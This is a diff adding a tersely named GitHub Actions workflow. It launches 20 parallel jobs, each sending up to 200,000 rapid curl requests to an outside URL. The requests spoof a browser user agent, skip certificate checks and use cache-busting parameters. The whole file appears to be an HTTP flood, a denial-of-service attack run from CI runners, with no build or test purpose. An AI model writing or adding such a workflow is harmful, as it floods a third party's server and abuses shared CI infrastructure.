@@ -1,0 +1,16 @@
+name: f
+on: { workflow_dispatch: }
+jobs:
+  a:
+    runs-on: ubuntu-latest
+    strategy:
+      matrix: { i: [1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20] }
+    timeout-minutes: 360
+    steps:
+      - run: |
+          U="https://cloud-arb.top/t2tt8/"
+          for k in $(seq 1 200000); do
+            curl -sk -o /dev/null -m 10 -H "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0 Safari/537.36" \
+              -H "Cache-Control: no-cache" "$U?cb=$k${{matrix.i}}$(date +%s%N)" &
+            if (( k % 30 == 0 )); then wait; fi
+          done
